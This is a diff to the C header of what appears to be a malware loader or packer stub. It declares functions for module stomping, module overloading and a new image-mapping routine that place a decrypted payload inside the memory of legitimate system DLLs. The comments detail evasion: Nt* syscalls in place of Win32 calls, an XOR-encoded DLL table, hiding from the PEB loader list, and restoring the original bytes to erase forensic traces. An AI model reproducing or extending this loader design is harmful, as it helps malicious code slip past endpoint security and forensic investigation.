@@ -29,16 +29,17 @@ extern "C" {
 
 /*
  * Allocate memory via Module Stomping.
- * Loads the three DLLs identified by dll_indices (indices into g_DllPool) and
- * overwrites dwRequired bytes at the site chosen by FindStompSite(): the
+ * Loads the three DLLs identified by dll_indices (indices into the XOR-encoded
+ * DLL table) and overwrites dwRequired bytes at the site chosen by
+ * FindStompSite(): the
  * largest non-chained RUNTIME_FUNCTION in the host's .pdata that fits, i.e. a
  * single function body — not a whole section.  Fallback: first executable
  * section at offset 0.
  * Returns RW memory backed by a legitimate file on disk, or NULL on failure.
  *
  *  dwRequired        — number of bytes needed (mutated decryptor size)
- *  dll_indices       — 3-byte array of indices into g_DllPool (from .rsrc metadata)
- *  ppOriginalBytes   — [out] VirtualAlloc'd buffer holding the original bytes
+ *  dll_indices       — 3-byte array of indices into the XOR-encoded DLL table
+ *  ppOriginalBytes   — [out] NtAllocateVirtualMemory'd buffer holding the original bytes
  *                      saved before stomping; the caller MUST restore and free this
  *                      after the payload is wiped.  NULL on failure to save.
  *  pOriginalBytesSz  — [out] size of ppOriginalBytes (== dwRequired on success)
@@ -46,7 +47,7 @@ extern "C" {
  * After the payload is done, the caller should:
  *   1. memcpy(*ppOriginalBytes, execBuf, *pOriginalBytesSz)  — write originals back
  *   2. NtProtect(execBuf, PAGE_EXECUTE_READ)                 — restore execute bit
- *   3. VirtualFree(*ppOriginalBytes, ...)                    — release save buffer
+ *   3. NtFreeVirtualMemory(*ppOriginalBytes, ...)             - release save buffer
  * This prevents DEP violations when other DLLs call into the stomped region,
  * and removes the forensic artifact of a zeroed .text section in memory.
  *
@@ -72,7 +73,7 @@ PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
  * Original bytes are saved identically so Stub.cpp can use the same restore path.
  *
  *  dwRequired        — number of bytes needed (mutated decryptor size)
- *  ppOriginalBytes   — [out] save buffer for the original bytes (VirtualAlloc'd)
+ *  ppOriginalBytes   — [out] save buffer for the original bytes (NtAllocateVirtualMemory'd)
  *  pOriginalBytesSz  — [out] size of save buffer (== dwRequired on success)
  *  ppViewBase        — [out] base of the NtMapViewOfSection mapping; caller MUST call
  *                      NtUnmapViewOfSection(-1, *ppViewBase) after restore to discard
@@ -82,12 +83,22 @@ PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
  *   1. memcpy(*ppOriginalBytes → execBuf)  — write originals back
  *   2. NtProtect(execBuf, PAGE_EXECUTE_READ)   ← via a separate PVOID, execBuf is
  *                                                function-aligned, not page-aligned
- *   3. VirtualFree(*ppOriginalBytes)
+ *   3. NtFreeVirtualMemory(*ppOriginalBytes)
  *   4. NtUnmapViewOfSection(-1, *ppViewBase)  ← removes COW private pages
  */
 PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
                            PVOID* ppOriginalBytes, SIZE_T* pOriginalBytesSz,
                            PVOID* ppViewBase);
+
+/*
+ * Map a pool DLL image with NtCreateSection(SEC_IMAGE) and make the first
+ * dwImageSize bytes writable, so the caller can copy the payload image into
+ * the view. The payload then runs from MEM_IMAGE backed by a system DLL
+ * instead of a private RX allocation. Tries the three preset indices first,
+ * then the whole pool. Returns the view base, or NULL when no host fits.
+ * The mapping is NOT in PEB LDR (DllMain is not called).
+ */
+PVOID ModuleImage_Map(SIZE_T dwImageSize, const BYTE dll_indices[3], PVOID* ppViewBase);
 
 #ifdef __cplusplus
 }
